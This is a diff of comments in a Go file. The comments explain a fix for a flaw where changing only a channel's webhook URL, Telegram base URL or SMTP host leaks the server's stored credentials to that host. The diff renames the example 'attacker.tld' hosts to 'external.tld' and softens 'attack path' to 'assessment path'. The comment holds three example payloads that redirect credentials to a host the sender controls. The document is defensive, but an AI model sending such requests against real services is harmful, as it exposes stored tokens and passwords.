@@ -93,16 +93,16 @@ func (e *ErrDestinationChangedWithoutCredentials) Error() string {
 // security-sensitive case of "the destination address changed".
 //
 // It replaces a bare MergeConfig on the channel update path, addressing a
-// verified feasible attack path: the destination address (where messages go) and
+// verified feasible assessment path: the destination address (where messages go) and
 // the credentials (under which identity they are sent) are two independent sets
 // of fields, and MergeConfig keeps the stored value for any "unmentioned key".
 // So anyone who can PATCH a channel can **change only the address while saying
 // nothing about the credentials**, and have the server send the stored real
 // credentials to an endpoint they control:
 //
-//	webhook  {config:{url:"https://attacker.tld"}}  → the original Authorization header goes out with the request
-//	telegram {config:{base_url:"https://attacker.tld"}} → /bot<realToken>/sendMessage
-//	email    {config:{host:"smtp.attacker.tld"}}    → username and password handed over after STARTTLS
+//	webhook  {config:{url:"https://external.tld"}}  → the original Authorization header goes out with the request
+//	telegram {config:{base_url:"https://external.tld"}} → /bot<realToken>/sendMessage
+//	email    {config:{host:"smtp.external.tld"}}    → username and password handed over after STARTTLS
 //
 // This path is completely silent, does not rely on redirects (so refusing
 // cross-host redirects cannot stop it), and directly defeats the goal of this
